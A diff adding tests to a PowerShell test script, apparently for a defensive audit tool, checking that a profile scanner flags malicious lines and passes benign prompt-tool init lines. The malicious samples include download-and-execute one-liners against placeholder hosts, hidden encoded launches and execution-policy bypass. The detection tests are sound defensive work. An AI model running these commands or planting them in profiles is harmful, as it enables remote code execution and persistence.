@@ -191,6 +191,28 @@ try {
     Assert-True (@($externalLoads).Count -eq 0 -and $unitHtml -match "Content-Security-Policy") "Report loads no external resources and sets a CSP" (@($externalLoads) -join ", ")
     Assert-True ($unitHtml.Contains("Unit info &lt;b&gt;markup&lt;/b&gt;") -and -not $unitHtml.Contains("<b>markup</b>")) "Finding titles are HTML-encoded in the report"
 
+    Write-TestHeader "PowerShell Profile Patterns"
+    . "$repoRoot\modules\Check-DefenseEvasion.ps1"
+    $benignProfiles = @(
+        'oh-my-posh init pwsh --config "$env:POSH_THEMES_PATH\theme.omp.json" | Invoke-Expression',
+        'Invoke-Expression (&starship init powershell)',
+        'Invoke-Expression (& { (zoxide init powershell | Out-String) })',
+        'Set-Location "$HOME\Downloads"',
+        'Set-PSReadLineOption -HistorySaveStyle SaveIncrementally # hidden history'
+    )
+    $maliciousProfiles = @(
+        'IEX (New-Object Net.WebClient).DownloadString("http://x/a.ps1")',
+        'Start-Process powershell -WindowStyle Hidden -ArgumentList "-enc AAAA"',
+        '[Convert]::FromBase64String($s)',
+        'powershell -ep bypass -file c:\x.ps1',
+        'iex (iwr http://x/a)',
+        'zoxide init powershell | Out-String | iex; iex (iwr x)'
+    )
+    $fp = @($benignProfiles | Where-Object { @(Get-ProfileSuspiciousPattern $_).Count -gt 0 })
+    $fn = @($maliciousProfiles | Where-Object { @(Get-ProfileSuspiciousPattern $_).Count -eq 0 })
+    Assert-True ($fp.Count -eq 0) "Prompt-tool init lines and plain words are not flagged in profiles" ($fp -join " | ")
+    Assert-True ($fn.Count -eq 0) "Download, decode, hidden-window and bypass code in profiles is still flagged" ($fn -join " | ")
+
     Write-TestHeader "Module Error Category"
     $moduleCats = @{}
     foreach ($m in Get-ChildItem "$repoRoot\modules" -Filter "Check-*.ps1") {
